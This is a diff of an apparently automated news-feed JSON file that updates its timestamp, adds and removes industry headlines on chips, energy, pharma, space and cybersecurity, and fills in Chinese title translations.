@@ -1,5 +1,5 @@
 {
- "generated_at": "2026/12/20 19:11:57",
+ "generated_at": "2026/12/20 19:31:52",
  "recent_days": 7,
  "industries": [
   {
@@ -265,6 +265,14 @@
      "zh": "What does Trump's 'made in China' remark expose about US chip export policy?"
     },
     {
+     "title": "China’s West Texas: Inside Inner Mongolia’s 34GW Datacenter Market",
+     "link": "https://newsletter.semianalysis.com/p/chinas-west-texas-inside-inner-mongolias",
+     "pubDate": "Sun, 20 Dec 2026 05:34:35 GMT",
+     "summary": "Busy racks, full substations, the world’s tallest cooling tower and a large pipeline waiting on chips, power, and land",
+     "source": "SemiAnalysis",
+     "zh": "China’s West Texas: Inside Inner Mongolia’s 34GW Datacenter Market"
+    },
+    {
      "title": "Kingwaytek eyes 2027 autonomous driving commercialization as new profit driver",
      "link": "https://www.digitimes.com/news/a20261218PD222/autonomous-driving-online-kingwaytek-2027-profit.html",
      "pubDate": "Sun, 20 Dec 2026 00:43:44 GMT",
@@ -487,14 +495,6 @@
      "summary": "Today’s chips are getting congested. So why not flip the wafer over, and double the available area? This week at the IEEE International Electron Devices Meeting in San Francisco, researchers discussed early research that shows the potential of this promising idea. For the past year, Intel Foundry ha",
      "source": "IEEE Spectrum 半导体",
      "zh": "The Backside of Future Chips Will Do More Than Deliver Power"
-    },
-    {
-     "title": "STMicro Hopes Its Manufacturing Expertise Will Unlock Optical Connectivity for AI",
-     "link": "https://www.eetimes.com/stmicro-hopes-its-manufacturing-expertise-will-unlock-optical-connectivity-for-ai/",
-     "pubDate": "Thu, 17 Dec 2026 19:10:12 +0000",
-     "summary": "Acquiring Almae's laser capabilities, STMicroelectronics aims to scale InP production to meet growing demand from hyperscalers, starting with AWS. The post STMicro Hopes Its Manufacturing Expertise Will Unlock Optical Connectivity for AI appeared first on EE Times .",
-     "source": "EE Times",
-     "zh": "STMicro Hopes Its Manufacturing Expertise Will Unlock Optical Connectivity for AI"
     }
    ]
   },
@@ -958,7 +958,7 @@
      "pubDate": "Sat, 19 Dec 2026 09:10:00 +0000",
      "summary": "This week, Women in Solar+ Europe gives voice to Courtney Clark, Head of Streetwork & Project Delivery at UK's Bauer Energy. shares her journey in the male-dominated energy sector, highlighting the importance of resilience, leadership and allyship. She advocates for greater gender diversity, equal o",
      "source": "pv magazine",
-     "zh": "‘I’m determined to build the balanced, inclusive team I never had the chance to work in myself’"
+     "zh": "“我决心建立一支平衡、包容的团队，这是我自己从未有过的机会”"
     },
     {
      "title": "6 MW rooftop PV goes live in Ireland thanks to funded PPA model",
@@ -966,7 +966,7 @@
      "pubDate": "Sat, 19 Dec 2026 08:00:00 +0000",
      "summary": "Activ8 Solar Energies CEO and founder Ciaran Marron told pv magazine how the company's funded PPA model works and the projects it has funded since it was introduced in May 2026. The post 6 MW rooftop PV goes live in Ireland thanks to funded PPA model appeared first on pv magazine Global .",
      "source": "pv magazine",
-     "zh": "6 MW rooftop PV goes live in Ireland thanks to funded PPA model"
+     "zh": "得益于购电协议资助模式，6 兆瓦屋顶光伏发电项目在爱尔兰投入使用"
     },
     {
      "title": "Active Surfaces raises $8 million to bring ultralight solar to weight-restricted roofs",
@@ -982,7 +982,7 @@
      "pubDate": "Sat, 19 Dec 2026 06:30:00 +0000",
      "summary": "Celloraa Energy plans to invest more than $325 million in solar cell, ingot and wafer manufacturing in Gujarat. Its 1.2 GW TOPCon solar cell facility in Surat is expected to be commissioned by the end of 2027. The post Celloraa Energy plans $325 million solar manufacturing investment in India appear",
      "source": "pv magazine",
-     "zh": "Celloraa Energy plans $325 million solar manufacturing investment in India"
+     "zh": "Celloraa Energy 计划在印度投资 3.25 亿美元太阳能制造"
     },
     {
      "title": "Can Elon Musk Really Launch Millions of Data Centers into Space?",
@@ -990,7 +990,7 @@
      "pubDate": "Fri, 18 Dec 2026 17:00:00 -0600",
      "summary": "Elon Musk wants to build a million data centers in space by 2040, and the United States has already approved the launch of one million data rockets to help make that dream become a reality. Just how much energy and money will it take to power such a lofty goal? And where will it all come from? Data ",
      "source": "OilPrice",
-     "zh": "Can Elon Musk Really Launch Millions of Data Centers into Space?"
+     "zh": "埃隆·马斯克真的能将数百万个数据中心发射到太空吗？"
     },
     {
      "title": "In major reversal, Farm Bill restores funding for farmers to go solar",
@@ -1022,7 +1022,7 @@
      "pubDate": "Fri, 18 Dec 2026 10:13:01 -0500",
      "summary": "The 400-MW, gas-fired Broadwing Energy Center outside Decatur, Illinois, is backed by Google and designed to store more than 2 million tons of CO2 annually on site. It&nbsp;has a build cost of more than $7,000/kW, according to a Jefferies analysis.",
      "source": "Utility Dive",
-     "zh": "Construction begins on large gas plant with carbon capture, possibly a first in the US"
+     "zh": "具有碳捕获功能的大型天然气工厂开始建设，这可能是美国首个"
     },
     {
      "title": "Manufacturing round-up: Midsummer equipment order, SolarMax manufacturing plant and Mission Solar, Tongwei new modules",
@@ -1038,7 +1038,7 @@
      "pubDate": "Fri, 18 Dec 2026 12:36:36 +0000",
      "summary": "We catch up with the CEO of BESS owner-operator BW ESS Erik Strømsø following a busy 2026, with the company now among Europe’s leading owner-operators.",
      "source": "Energy Storage News",
-     "zh": "Interview: BW ESS’s Erik Strømsø on expansion, MACSE returns and BESS supplier consolidation"
+     "zh": "采访：BW ESS 的 Erik Strømsø 谈扩张、MACSE 回报和 BESS 供应商整合"
     },
     {
      "title": "Making the most of every ray: the next chapter of solar and energy storage",
@@ -1046,7 +1046,7 @@
      "pubDate": "Fri, 18 Dec 2026 11:41:49 +0000",
      "summary": "As renewable energy enters a new phase, the convergence of solar, storage and grid-supporting technologies is reshaping how clean electricity is generated, managed and delivered.",
      "source": "PV Tech",
-     "zh": "Making the most of every ray: the next chapter of solar and energy storage"
+     "zh": "充分利用每一束光线：太阳能和储能的新篇章"
     },
     {
      "title": "India’s MNRE proposes ALMM regime for solar inverters",
@@ -1062,7 +1062,7 @@
      "pubDate": "Fri, 18 Dec 2026 10:30:17 +0000",
      "summary": "Crux raised US$100 million in Series C funding led by G2 Venture Partners and CalSTRS to expand US energy financing.",
      "source": "PV Tech",
-     "zh": "Crux raises US$100 million in Series C funding"
+     "zh": "Crux 筹集 1 亿美元 C 轮融资"
     },
     {
      "title": "Recurrent Energy begins commercial operations at Arizona solar and BESS projects",
@@ -1070,7 +1070,7 @@
      "pubDate": "Fri, 18 Dec 2026 10:14:01 +0000",
      "summary": "Canadian Solar subsidiary Recurrent Energy has commissioned its 150MWac Papago solar project and 600MWh Desert Bloom BESS in Arizona.",
      "source": "PV Tech",
-     "zh": "Recurrent Energy begins commercial operations at Arizona solar and BESS projects"
+     "zh": "Recurrent Energy 开始在亚利桑那州太阳能和 BESS 项目进行商业运营"
     },
     {
      "title": "Gigawatt-hour-scale projects and growth outside of China defined 2026 in battery storage, Benchmark says",
@@ -1078,7 +1078,7 @@
      "pubDate": "Fri, 18 Dec 2026 10:03:27 +0000",
      "summary": "This year saw a wave of gigawatt-hour-scale battery storage projects built in ten different countries, with total storage deployments expected to rise 34% from 2025 figures.",
      "source": "Energy Storage News",
-     "zh": "Gigawatt-hour-scale projects and growth outside of China defined 2026 in battery storage, Benchmark says"
+     "zh": "Benchmark 表示，吉瓦时规模的项目和中国以外的增长定义了 2026 年电池存储领域的发展"
     },
     {
      "title": "EnBW, Luxcara and ju:niz, Tesvolt & Envision advance 3.5GWh of 4/5-hour German BESS ahead of 2027 FID deadline",
@@ -1086,7 +1086,7 @@
      "pubDate": "Fri, 18 Dec 2026 09:54:17 +0000",
      "summary": "A flurry of Germany project news: EnBW has taken FID on a 2.7GWh BESS, Luxcara is proceeding to construction on a 600MWh one, while ju:niz Energy, Tesvolt & Envision have reached RTB on a 240MWh system.",
      "source": "Energy Storage News",
-     "zh": "EnBW, Luxcara and ju:niz, Tesvolt & Envision advance 3.5GWh of 4/5-hour German BESS ahead of 2027 FID deadline"
+     "zh": "EnBW、Luxcara 和 ju:niz、Tesvolt 和 Envision 在 2027 年 FID 截止日期前推进 3.5GWh 4/5 小时德国 BESS"
     }
    ]
   },
@@ -1142,7 +1142,7 @@
      "pubDate": "Fri, 18 Dec 2026 18:17:08 +0000",
      "summary": "The German government is looking to reimburse drugmakers, in a potential win for pharma companies that have been lobbying for the country to improve its drug pricing system. Germany revealed changes to how it pays ...",
      "source": "Endpoints News",
-     "zh": "Germany takes a step to make its drug market more appealing to pharma companies"
+     "zh": "德国采取措施提高药品市场对制药公司的吸引力"
     },
     {
      "title": "STAT+: FDA proposes rule to speed up clinical trials, names participants in pilot program",
@@ -1190,7 +1190,7 @@
      "pubDate": "Fri, 18 Dec 2026 15:27:03 +0000",
      "summary": "The CDC is reinstating about 250 employees who were part of a court battle over federal government layoffs.",
      "source": "STAT News",
-     "zh": "CDC director announces some laid-off employees are returning to agency"
+     "zh": "疾病预防控制中心主任宣布一些下岗员工将重返机构"
     },
     {
      "title": "STAT+: Up and down the ladder: The latest comings and goings",
@@ -1270,7 +1270,7 @@
      "pubDate": "Thu, 17 Dec 2026 12:13:00 -0500",
      "summary": "News that intismeran cleared an interim study threshold suggested to investors that it could be useful treating more than just melanoma &mdash; and added billions to both companies' stock prices.",
      "source": "BioPharma Dive",
-     "zh": "Moderna, Merck vaccine shows ‘early signal’ of activity in bladder cancer"
+     "zh": "Moderna 和默克疫苗显示出膀胱癌活性的“早期信号”"
     },
     {
      "title": "Airfield, backed by J&J, starts up with $285M and a lung drug from China",
@@ -1321,14 +1321,6 @@
      "zh": "SpaceX fuels up Starship Super Heavy booster ahead of 1st-ever Florida launch (photos)"
     },
     {
-     "title": "Starship Flight 16 set for launch with double catch attempt at Starbase",
-     "link": "https://www.nasaspaceflight.com/2026/12/starship-flight-16-catch-ship-booster/",
-     "pubDate": "Sun, 20 Dec 2026 04:17:49 +0000",
-     "summary": "Following the historic catch of Ship 42 on Flight 15, SpaceX is preparing to launch… The post Starship Flight 16 set for launch with double catch attempt at Starbase appeared first on NASASpaceFlight.com .",
-     "source": "NASASpaceflight",
-     "zh": "Starship Flight 16 set for launch with double catch attempt at Starbase"
-    },
-    {
      "title": "SpaceX stacks Starship megarocket ahead of Flight 16 double-catch mission (photos)",
      "link": "https://www.space.com/space-exploration/launches-spacecraft/spacex-stacks-starship-megarocket-ahead-of-flight-16-double-catch-mission-photos",
      "pubDate": "Sat, 19 Dec 2026 17:45:09 +0000",
@@ -1358,15 +1350,7 @@
      "pubDate": "Sat, 19 Dec 2026 15:00:00 +0000",
      "summary": "Scientists know how to improve aurora forecasts, but everything depends on investment in space missions that collect the data forecasting models — including AI — need.",
      "source": "Space.com",
-     "zh": "Will we ever be able to accurately predict the northern lights?"
-    },
-    {
-     "title": "Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A",
-     "link": "https://www.nasaspaceflight.com/2026/12/starship-flight-16-pad-2-24-completes-first-tanking-39a/",
-     "pubDate": "Sat, 19 Dec 2026 06:01:22 +0000",
-     "summary": "SpaceX has two Super Heavy boosters standing on launch mounts on two coasts, with Starship… The post Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A appeared first on NASASpaceFlight.com .",
-     "source": "NASASpaceflight",
-     "zh": "Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A"
+     "zh": "我们能够准确预测北极光吗？"
     },
     {
      "title": "APOD: 2026 December 19 – Pinhole Panorama Solargraph",
@@ -1465,22 +1449,6 @@
      "zh": "Ground system issue scrubs European Ariane 6 rocket launch of polar-orbiting weather satellite"
     },
     {
-     "title": "Weather further delays Ariane 6 launch with MetOp-SGB1",
-     "link": "https://www.nasaspaceflight.com/2026/12/ariane-6-metop-sgb1/",
-     "pubDate": "Thu, 17 Dec 2026 22:29:45 +0000",
-     "summary": "Arianespace’s Ariane 6 launch with EUMETSAT’s MetOp-SGB1 weather satellite has been delayed until at least… The post Weather further delays Ariane 6 launch with MetOp-SGB1 appeared first on NASASpaceFlight.com .",
-     "source": "NASASpaceflight",
-     "zh": "Weather further delays Ariane 6 launch with MetOp-SGB1"
-    },
-    {
-     "title": "Terran R hits major testing and Florida pad milestones ahead of 2027 debut",
-     "link": "https://www.nasaspaceflight.com/2026/12/terran-r-testing-florida-pad-milestones-2027/",
-     "pubDate": "Thu, 17 Dec 2026 19:47:35 +0000",
-     "summary": "Relativity Space is closing out 2026 with its first Terran R booster mated in Long… The post Terran R hits major testing and Florida pad milestones ahead of 2027 debut appeared first on NASASpaceFlight.com .",
-     "source": "NASASpaceflight",
-     "zh": "Terran R hits major testing and Florida pad milestones ahead of 2027 debut"
-    },
-    {
      "title": "Using space to fix the weather forecast with Rei Goffer",
      "link": "https://spacenews.com/using-space-to-fix-the-weather-forecast-with-rei-goffer/",
      "pubDate": "Thu, 17 Dec 2026 18:31:12 +0000",
@@ -1521,20 +1489,52 @@
      "zh": "FCC Watchdog Urges Congressional Oversight of ODC Approvals"
     },
     {
-     "title": "ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware",
-     "link": "https://www.nasaspaceflight.com/2026/12/esa-imm26/",
-     "pubDate": "Wed, 16 Dec 2026 23:45:12 +0000",
-     "summary": "The European Space Agency (ESA) has received a political mandate to begin developing independent human… The post ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware appeared first on NASASpaceFlight.com .",
-     "source": "NASASpaceflight",
-     "zh": "ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware"
-    },
-    {
      "title": "MVPCU: The Game-Changing Centralized Power Conditioning Unit",
      "link": "https://spacenews.com/mvpcu-the-game-changing-centralized-power-conditioning-unit/",
      "pubDate": "Wed, 16 Dec 2026 19:02:39 +0000",
      "summary": "Designed to support the full spectrum of satellite platforms from lower-cost, highly adaptable SmallGEO satellites to large-scale BigGEO telecommunications platforms, multi-orbit constellations, and complex scientific observatories the MVPCU establishes a […] The post MVPCU: The Game-Changing Centra",
      "source": "SpaceNews",
      "zh": "MVPCU: The Game-Changing Centralized Power Conditioning Unit"
+    },
+    {
+     "title": "Seagate Space and LEAP Partner to Expand Offshore Launch Capabilities",
+     "link": "https://spacenews.com/seagate-space-and-leap-partner-to-expand-offshore-launch-capabilities/",
+     "pubDate": "Wed, 16 Dec 2026 15:00:00 +0000",
+     "summary": "PETERSBURG, FL – December 16, 2026 – Seagate Space Corporation and LEAP have signed a Memorandum of Understanding (MoU) to advance offshore launch capabilities, expanding the geographic reach and operational […] The post Seagate Space and LEAP Partner to Expand Offshore Launch Capabilities appeared ",
+     "source": "SpaceNews",
+     "zh": "Seagate Space and LEAP Partner to Expand Offshore Launch Capabilities"
+    },
+    {
+     "title": "The Space Industry’s Next Giant Leap Starts at Purdue",
+     "link": "https://spacenews.com/the-space-industrys-next-giant-leap-starts-at-purdue/",
+     "pubDate": "Wed, 16 Dec 2026 15:00:00 +0000",
+     "summary": "For generations, Purdue University has helped educate and train the professionals at the heart of America’s space program. The post The Space Industry’s Next Giant Leap Starts at Purdue appeared first on SpaceNews .",
+     "source": "SpaceNews",
+     "zh": "The Space Industry’s Next Giant Leap Starts at Purdue"
+    },
+    {
+     "title": "SpaceX Falcon launches data satellites for the U.S. Space Force",
+     "link": "https://spaceflightnow.com/2026/12/16/live-coverage-spacex-falcon-to-launch-data-satellites-for-the-u-s-space-force/",
+     "pubDate": "Wed, 16 Dec 2026 00:39:49 +0000",
+     "summary": "The USSF-491 mission was the eighth mission supporting the U.S. Space Force’s Space Data Network (SDN) Backbone constellation. Liftoff from pad 4E at Vandenberg Space Force Base took place at 10:19 p.m. PST (1:19 p.m. EST / 0619 UTC).",
+     "source": "Spaceflight Now",
+     "zh": "SpaceX Falcon launches data satellites for the U.S. Space Force"
+    },
+    {
+     "title": "SpaceX’s Starship Super Heavy booster arrives in Florida for pre-launch testing",
+     "link": "https://spaceflightnow.com/2026/12/14/spacexs-starship-super-heavy-booster-arrives-in-florida-for-pre-launch-testing/",
+     "pubDate": "Mon, 14 Dec 2026 03:15:41 +0000",
+     "summary": "SpaceX crews transported the Starship Super Heavy booster targeted for a Florida launch in early 2027 to the company's new Gigabay facility at Kennedy Space Center Sunday morning after rolling the more than 200-foot-tall partially assembled rocket off its transport barge.",
+     "source": "Spaceflight Now",
+     "zh": "SpaceX’s Starship Super Heavy booster arrives in Florida for pre-launch testing"
+    },
+    {
+     "title": "SpaceX launches satellites for the Space Force to aid tracking airborne targets",
+     "link": "https://spaceflightnow.com/2026/12/14/live-coverage-spacex-to-launch-satellites-for-the-space-force-to-aid-tracking-airborne-targets/",
+     "pubDate": "Mon, 14 Dec 2026 01:15:02 +0000",
+     "summary": "The mission was the fourth in support of the U.S. Space Force’s Space-Based Airborne Moving Target Indicator (SB-AMTI) program. Liftoff from pad 4E at Vandenberg Space Force Base happened at 6:10 p.m. PST (9:10 p.m. EST / 0210 UTC).",
+     "source": "Spaceflight Now",
+     "zh": "SpaceX launches satellites for the Space Force to aid tracking airborne targets"
     }
    ]
   },
@@ -1590,7 +1590,7 @@
      "pubDate": "Sat, 19 Dec 2026 12:53:54 +0530",
      "summary": "A critical flaw in the Linux kernel's TCP code has been triggered over a single ordinary TCP connection, in a lab test that Google Project Zero researcher Jann Horn published yesterday. The result shows that a server is not out of the flaw's reach just because Multipath TCP is switched off. A kernel",
      "source": "The Hacker News",
-     "zh": "Google Finds New Way to Trigger Critical Linux Kernel Flaw Without Multipath TCP"
+     "zh": "谷歌找到了无需多路径 TCP 即可触发关键 Linux 内核缺陷的新方法"
     },
     {
      "title": "Five Fake Meta Muse Apps on Apple's App Store Hijack Facebook Accounts Despite 2FA",
@@ -1638,7 +1638,7 @@
      "pubDate": "Fri, 18 Dec 2026 15:12:09 -0500",
      "summary": "Two major Polish energy firms, Orlen and Tauron, have been hit by cyberattacks that disrupted operations and may have compromised data. [...]",
      "source": "BleepingComputer",
-     "zh": "Polish energy giants hit by cyberattacks disrupting gas station sales"
+     "zh": "波兰能源巨头遭受网络攻击，扰乱加油站销售"
     },
     {
      "title": "Side-channel attack could leak 1Password vault data to any site",
@@ -1646,7 +1646,7 @@
      "pubDate": "Fri, 18 Dec 2026 14:54:51 -0500",
      "summary": "A vulnerability in the 1Password browser extension, in its default configuration, could leak email addresses, users' names, and credit card data to any website users visit with their password vault is unlocked. [...]",
      "source": "BleepingComputer",
-     "zh": "Side-channel attack could leak 1Password vault data to any site"
+     "zh": "侧通道攻击可能会将 1Password 保险库数据泄露到任何站点"
     },
     {
      "title": "Max-Severity Cisco, Barracuda Edge Device Flaws Under Attack",
@@ -1654,7 +1654,7 @@
      "pubDate": "Fri, 18 Dec 2026 18:38:26 GMT",
      "summary": "Organizations need to patch or replace their edge devices quickly to protect against exploitation of the bugs, now listed in CISA's Known Exploited Vulnerabilities catalog.",
      "source": "Dark Reading",
-     "zh": "Max-Severity Cisco, Barracuda Edge Device Flaws Under Attack"
+     "zh": "严重程度最高的思科、梭子鱼边缘设备缺陷受到攻击"
     },
     {
      "title": "New Rust-Based SUOMIRAT Backdoor With Worming Capabilities Deployed via ClickFix Attacks",
@@ -1678,7 +1678,7 @@
      "pubDate": "Fri, 18 Dec 2026 15:00:00 GMT",
      "summary": "If your team can't report time to ownership, you need to build that metric.",
      "source": "Dark Reading",
-     "zh": "Time to Ownership Is Your Largest Hidden Delay in Reducing Risk"
+     "zh": "拥有时间是降低风险的最大隐藏延迟"
     },
     {
      "title": "In Other News: Deloitte Breach Affects 390k, Google’s Gemini Titanium, Record Crypto Theft",
@@ -1686,7 +1686,7 @@
      "pubDate": "Fri, 18 Dec 2026 14:36:17 +0000",
      "summary": "Noteworthy stories that might have slipped under the radar: NemesIIS worm, Barnes & Noble cybersecurity incident, critical VMware Kubernetes flaw. The post In Other News: Deloitte Breach Affects 390k, Google’s Gemini Titanium, Record Crypto Theft appeared first on SecurityWeek .",
      "source": "SecurityWeek",
-     "zh": "In Other News: Deloitte Breach Affects 390k, Google’s Gemini Titanium, Record Crypto Theft"
+     "zh": "其他新闻：德勤违规影响 390k，谷歌的 Gemini Titanium，创纪录的加密货币盗窃"
     },
     {
      "title": "Fake Job Interview Led to 1Password Data Breach",
@@ -1702,7 +1702,7 @@
      "pubDate": "Fri, 18 Dec 2026 14:00:00 GMT",
      "summary": "The G7 Working Group on Cybersecurity says attacks on small and midsize enterprises (SMEs) put supply chains and the great economy at risk.",
      "source": "Dark Reading",
-     "zh": "Amid Increasing Attacks, Small Businesses Need More Government Support"
+     "zh": "在攻击不断增加的情况下，小型企业需要更多政府支持"
     },
     {
      "title": "Microsoft Security Scan Triggered Major Azure Outage",
@@ -1734,7 +1734,7 @@
      "pubDate": "Thu, 17 Dec 2026 22:35:32 GMT",
      "summary": "The healthcare giant is juggling cyber incidents across two separate divisions, which affect millions.",
      "source": "Dark Reading",
-     "zh": "Abbott Suffers 14M+ Data Breach & Class 1 Device Recall"
+     "zh": "Abbott 遭受​​超过 1400 万次数据泄露和 1 类设备召回"
     },
     {
      "title": "AI Attack Tools are Making Margin Calls on Tech Debt",
@@ -1753,12 +1753,28 @@
    "total": 18,
    "items": [
     {
+     "title": "The Best Aer Deals (2026): 15% Off Travel Backpacks, Slings, and More",
+     "link": "https://www.wired.com/story/best-aer-deals-december-2026/",
+     "pubDate": "Sun, 20 Dec 2026 11:15:00 +0000",
+     "summary": "Our favorite commuter, weekend, and travel backpacks are a clean 15 percent off, with fast and free holiday shipping too.",
+     "source": "WIRED",
+     "zh": "The Best Aer Deals (2026): 15% Off Travel Backpacks, Slings, and More"
+    },
+    {
+     "title": "美古密谈内幕：特朗普以武力相逼，究竟想从古巴得到什么？",
+     "link": "https://www.huxiu.com/article/4915099.html?f=rss",
+     "pubDate": "Sun, 20 Dec 2026 19:10:01 +0800",
+     "summary": "本文来自微信公众号： IPP评论 ，作者：IPP编译，原文标题：《美古密谈内幕：特朗普以武力相逼，究竟想从古巴得到什么？｜IPP编译》 【导语】12月11日，美国《大西洋月刊》披露，一项旨在更换古巴最高领导层的军事行动方案正等待特朗普和国务卿鲁比奥批准，美方最快可能于年底前动武。另据《华尔街日报》12月18日报道，特朗普政府正试图借助军事干预的威胁，迫使古巴在谈判桌上作出进一步让步。 此前，持续近一年的经济制裁和能源封锁，已将古巴逼到经济崩溃的边缘。今年以来，古巴全国电网经历了八次全面瘫痪，镍、钴生产陷入停顿。古巴政府预计，今年国内生产总值创下1993年以来的最大降幅。为换取美国放松制裁和封锁",
+     "source": "虎嗅",
+     "zh": "美古密谈内幕：特朗普以武力相逼，究竟想从古巴得到什么？"
+    },
+    {
      "title": "10 Best Coffee Subscriptions (2026), Tested by Caffeine Hounds",
      "link": "https://www.wired.com/story/best-coffee-subscription/",
      "pubDate": "Sun, 20 Dec 2026 11:06:00 +0000",
      "summary": "We tried dozens of the best coffee subscriptions to find freshly roasted, delicious coffee for every taste.",
      "source": "WIRED",
-     "zh": "10 Best Coffee Subscriptions (2026), Tested by Caffeine Hounds"
+     "zh": "10 款最佳咖啡订阅 (2026)，经 Caffeine Hounds 测试"
     },
     {
      "title": "员工实发8.61元，宏胜剑指300亿：宗馥莉改革两年，娃哈哈越改越乱？",
@@ -1775,6 +1791,22 @@
      "summary": "Harry McCracken / Fast Company : A look at the Chan Zuckerberg Initiative's Biohub, which released an open-source &ldquo;world model of protein biology&rdquo; in May to advance AI-driven medical research &nbsp; &mdash;&nbsp; &ldquo;You've got to be joking!&rdquo;&nbsp; &mdash;&nbsp; Priscilla Chan i",
      "source": "Techmeme",
      "zh": "A look at the Chan Zuckerberg Initiative&apos;s Biohub, which released an open-source \"world model of protein biology\" in May to advance AI-driven medical research (Harry McCracken/Fast Company)"
+    },
+    {
+     "title": "深光影像预告 HORIZON 中画幅镜头：等效全画幅焦距 45mm，12 月 31 日发布",
+     "link": "https://www.ithome.com/1/044/807.htm",
+     "pubDate": "Sun, 20 Dec 2026 10:58:42 GMT",
+     "summary": "IT之家 12 月 20 日消息，深光影像今日在微博预告“深光 HORIZON”中画幅镜头，提供富士 GFX 卡口版本， 该产品将在 12 月 31 日发布 。 据介绍，该镜头主打轻型设计，等效全画幅焦距 45mm，最大光圈 F2.0，内置 STM（步进马达），号称可实现“安静对焦”。镜头采用全金属设计，带有对焦环、光圈环等。 截至目前，深光影像暂未公布该镜头的详细参数，IT之家将持续关注，第一时间带来最新消息。",
+     "source": "IT之家",
+     "zh": "深光影像预告 HORIZON 中画幅镜头：等效全画幅焦距 45mm，12 月 31 日发布"
+    },
+    {
+     "title": "让生产线上的机械臂和机器人摆脱有线连接，6G 工业场景技术试验在湖北武汉启动",
+     "link": "https://www.ithome.com/1/044/806.htm",
+     "pubDate": "Sun, 20 Dec 2026 10:57:00 GMT",
+     "summary": "IT之家 12 月 20 日消息，据央视新闻报道，近日，按照工业和信息化部 6G 创新发展部省协同试点工作要求，电信运营商、电信设备商联合生产制造企业在湖北武汉启动 6G 工业场景技术试验，探索新一代通信网在工业领域的应用方向。 这次技术试验由中国移动依托武汉 TCL 空调工厂开展，试验在不改变工厂现有生产网络和生产运行体系的前提下，围绕工业控制、智能物流、数字孪生等方向开展相关技术验证和应用场景研究，为 6G 技术在真实行业环境中的研究探索提供实践条件。 技术人员在车间里调试 6G 终端原型样机和网络设备，关联试验装置与生产控制总线。 这个试验环境让生产线上的机械臂和机器人摆脱有线连接 ，实",
+     "source": "IT之家",
+     "zh": "让生产线上的机械臂和机器人摆脱有线连接，6G 工业场景技术试验在湖北武汉启动"
     },
     {
      "title": "香港豪宅卖爆了，到底谁在买？",
@@ -1806,7 +1838,7 @@
      "pubDate": "Sun, 20 Dec 2026 10:30:00 +0000",
      "summary": "OpenAI’s desktop agent played Candy Crush, replied to my TikTok DMs, and haggled over a pair of Doc Martens. It’s scary fast and got me $20 off.",
      "source": "WIRED",
-     "zh": "I Let OpenAI’s Skydive Loose on My iPhone—and I Could Barely Keep Up"
+     "zh": "我在 iPhone 上随意使用 OpenAI 的 Skydive，但我几乎跟不上"
     },
     {
      "title": "和科学家谈商业，为什么总是没有下一步？",
@@ -1820,7 +1852,7 @@
      "title": "Google confirms sign-in requirement for extensive search results",
      "link": "https://www.androidauthority.com/google-search-account-comment-3747661/",
      "pubDate": "Sun, 20 Dec 2026 10:19:42 +0000",
-     "summary": "Article URL: https://www.androidauthority.com/google-search-account-comment-3747661/ Comments URL: https://news.ycombinator.com/item?id=50975289 Points: 16 # Comments: 2",
+     "summary": "Article URL: https://www.androidauthority.com/google-search-account-comment-3747661/ Comments URL: https://news.ycombinator.com/item?id=50975289 Points: 23 # Comments: 2",
      "source": "Hacker News",
      "zh": "Google confirms sign-in requirement for extensive search results"
     },
@@ -1857,44 +1889,12 @@
      "zh": "Meta 将为 Muse 智能体推出“兴趣”连接器：利用聊天内容为 Facebook 和 Instagram 投放个性化广告"
     },
     {
-     "title": "3年制医学院来了，靠谱吗？最新数据公布",
-     "link": "https://www.huxiu.com/article/4915091.html?f=rss",
-     "pubDate": "Sun, 20 Dec 2026 18:09:18 +0800",
-     "summary": "本文来自微信公众号： 医学界 ，责编：汪航，作者：科学·专业·善良 美国35所医学院试水三年制，一项涉及4.3万名住院医师的研究，揭示了缩短学制后的临床工作表现。 美国多所医学院试行多年的三年制项目，迎来了一次全国性检验。 12月9日，《美国医学会杂志》子刊JAMA Network Open发表了一项涉及全美153所医学院、4.3万余名住院医师的研究。结果显示：入职头半年，带教老师对三年制和四年制毕业生的总体评价相近。 美国是全球医学教育领域最具影响力的国家之一。在当地，医学生通常先读完4年本科，再读4年医学院，毕业后还要接受3至7年的住院医师培训。 如今，这套沿用多年的“4＋4”培养模式，有",
-     "source": "虎嗅",
-     "zh": "3年制医学院来了，靠谱吗？最新数据公布"
-    },
-    {
-     "title": "优必选发布 Thinker-RSI 人形机器人自进化框架，抓放成功率从 6% 升至 44%",
-     "link": "https://www.ithome.com/1/044/790.htm",
-     "pubDate": "Sun, 20 Dec 2026 10:02:48 GMT",
-     "summary": "IT之家 12 月 20 日消息，优必选今日推出 Thinker-RSI 框架，将递归自我改进（Recursive Self-Improvement，RSI）引入人形机器人全身控制：机器人在行动前预测世界变化，执行中根据实测结果纠错；智能体 Astra 可借助多模态记忆调取过去成功操作的关键画面与检查方法，指导下一次行动。 据官方公布信息，Thinker-RSI 采用三层架构：S2 智能体层负责规划、记忆与检查，S1 技能层收纳 VLA、世界模型、Text2Motion 等全身与半身操作技能，S0 控制器负责底层执行。 框架核心为 双环递归自进化机制 ：Harness RSI 迭代完善校验标准",
-     "source": "IT之家",
-     "zh": "优必选发布 Thinker-RSI 人形机器人自进化框架，抓放成功率从 6% 升至 44%"
-    },
-    {
-     "title": "华境未来三年将重点布局 SUV 市场：8 系 SUV 明年二季度亮相，目前不会规划 10 万以下的车",
-     "link": "https://www.ithome.com/1/044/788.htm",
-     "pubDate": "Sun, 20 Dec 2026 09:59:58 GMT",
-     "summary": "IT之家 12 月 20 日消息，据易车报道，在华境 S 五座版上市发布会后的媒体沟通会上，上汽通用五菱市场总监思行表示，以华境命名的首款新车将于明年二季度与大家见面。 上汽通用五菱华境策略总监黄俊强调， 这款车是华境系列的 8 系 SUV ，开发工作正在紧锣密鼓地推进，以确保明年二季度顺利见面。 官方表示，华境今年下半年已申报一批新商标， 明年将从中选定一款，作为华境品牌的正式商标图形，即文字与图形组合的商标 。 官方透露，华境后面还会有 7 系的 SUV。家用、智能、科技的家庭 SUV 将会是华境未来两三年重点布局的产品方向，价格覆盖 15-25 万元区间， 华境品牌目前不会规划 10 万",
-     "source": "IT之家",
-     "zh": "华境未来三年将重点布局 SUV 市场：8 系 SUV 明年二季度亮相，目前不会规划 10 万以下的车"
-    },
-    {
-     "title": "一人公司兴起，酒店靠「拼桌年会」拿下大结果？",
-     "link": "https://www.huxiu.com/article/4915089.html?f=rss",
